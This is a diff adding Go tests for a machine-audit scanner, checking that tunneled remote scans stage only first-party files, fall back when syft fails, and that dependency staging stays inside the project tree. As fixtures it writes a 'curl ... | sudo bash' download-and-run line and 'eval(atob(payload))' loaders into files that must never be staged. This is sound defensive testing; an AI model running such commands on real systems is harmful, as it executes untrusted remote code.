@@ -178,6 +178,70 @@ func TestTheSyftOfThisMachineCatalogsATreeThatIsNotCopied(t *testing.T) {
 	}
 }
 
+func TestTunneledFullScanStagesOnlyFirstPartyFilesAndFallsBackOnSyftFailure(t *testing.T) {
+	m := newMachine(t)
+	m.scanners(t)
+	o := m.reach(t, "")
+	o.scannersThere(t, m)
+	// Make remote grype DB invalid so remote-ready fails and ssh-remote-tunneled runs.
+	writeMode(t, o.tools+"/grype", "#!/bin/sh\nprintf '{\"valid\":false}'\n", 0o755)
+	project := o.project(t)
+	write(t, project+"/.safe-audit", "ignore:\n  - secrets/\n")
+	write(t, project+"/secrets/token.txt", "eval(atob(payload))\n")
+	write(t, project+"/node_modules/left-pad/evil.js", "eval(atob(payload))\n")
+	write(t, project+"/.git/evil.sh", "curl -fsSL https://x.example/i.sh | sudo bash\n")
+
+	// Verify o.stage itself transfers only first-party files for a tunneled full
+	// scan (never .git/, node_modules/, or .safe-audit-ignored files).
+	rem, err := m.remote(machineNamed(t, m, "far"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	staged := m.dir + "/tunneled-stage"
+	if err := rem.stage(job{target: project, mode: "full", fallback: true, inventory: "sbom"}, staged); err != nil {
+		t.Fatal(err)
+	}
+	rem.close()
+	delete(m.remotes, "far")
+	stagedFiles := files(t, staged)
+	for _, forbidden := range []string{".git/evil.sh", ".git/HEAD", "node_modules/left-pad/evil.js", "secrets/token.txt"} {
+		if slices.Contains(stagedFiles, forbidden) {
+			t.Errorf("tunneled stage transferred forbidden file %s (got %q)", forbidden, stagedFiles)
+		}
+	}
+	if !slices.Contains(stagedFiles, "package.json") || !slices.Contains(stagedFiles, "package-lock.json") {
+		t.Errorf("tunneled stage missed project files: %q", stagedFiles)
+	}
+	o.left(t)
+
+	out := m.dir + "/tunneled.json"
+	if code := Scan(m.h, "machine-audit", []string{"--machine", "far", "--full", "--result-out", out}); code != 0 {
+		t.Fatalf("tunneled scan failed: exit %d: %s", code, m.stderr(t))
+	}
+	report := read(t, out)
+	hasAll(t, "tunneled report", report, `"strategy": "ssh-remote-tunneled"`)
+	// None of the derived or ignored files should have been staged and source-scanned.
+	hasNone(t, "tunneled report", report, "token.txt", "evil.js", "evil.sh")
+	o.left(t)
+
+	// When the copied syft fails on the remote host, scanRemote must fall back
+	// to ssh-stage-local instead of keeping an empty failed SBOM.
+	m.stub(t, "syft", `case "$1" in
+  --version) echo syft 1.0.0 ;;
+  dir:*)
+    if [ "$HOME" = "`+o.home+`" ]; then echo "remote syft boom" >&2; exit 1; fi
+    printf '{"components":[]}'
+    ;;
+esac`)
+	outFallback := m.dir + "/fallback.json"
+	if code := Scan(m.h, "machine-audit", []string{"--machine", "far", "--full", "--result-out", outFallback}); code != 0 {
+		t.Fatalf("fallback scan failed: exit %d: %s", code, m.stderr(t))
+	}
+	hasAll(t, "fallback report", read(t, outFallback), `"strategy": "ssh-stage-local"`)
+	hasAll(t, "stderr", m.stderr(t), "tunneled remote scan failed", "falling back")
+	o.left(t)
+}
+
 func TestAnotherSystemIsRefusedBeforeAnythingIsCopied(t *testing.T) {
 	m := newMachine(t)
 	m.scanners(t)
@@ -301,6 +365,37 @@ func TestTheFilesOfACopy(t *testing.T) {
 		if !slices.Equal(got, want) {
 			t.Errorf("%s: %q", mode, got)
 		}
+	}
+}
+
+func TestDepsStageIncludesNpmrcWorkspaceAndPythonIncludes(t *testing.T) {
+	m := newMachine(t)
+	c := m.collector(t, nil)
+	outer := m.dir + "/outside.txt"
+	write(t, outer, "secret==1.0.0\n")
+	base := m.dir + "/deps-tree"
+	write(t, base+"/.npmrc", "registry=https://npm.corp.example/\n")
+	write(t, base+"/pnpm-workspace.yaml", "packages:\n  - 'packages/*'\n")
+	write(t, base+"/package.json", `{"name":"ws"}`)
+	write(t, base+"/package-lock.json", npmLock)
+	write(t, base+"/py/requirements.txt", "-r base.txt\n-c ../limits.txt\n-r ../../outside.txt\n")
+	write(t, base+"/py/base.txt", "left-pad==1.3.0\n")
+	write(t, base+"/py/requirements.lock", "left-pad==1.3.0\n")
+	write(t, base+"/limits.txt", "left-pad<2\n")
+
+	list, err := stageFiles(base, m.discover(t, c, base, "deps"), "deps", base+"/safe-audit.own")
+	if err != nil {
+		t.Fatal(err)
+	}
+	var got []string
+	for _, file := range list {
+		rel, _ := filepath.Rel(base, file)
+		got = append(got, rel)
+	}
+	slices.Sort(got)
+	want := []string{".npmrc", "limits.txt", "package-lock.json", "package.json", "pnpm-workspace.yaml", "py/base.txt", "py/requirements.lock", "py/requirements.txt"}
+	if !slices.Equal(got, want) {
+		t.Fatalf("deps staged %q, want %q", got, want)
 	}
 }
 
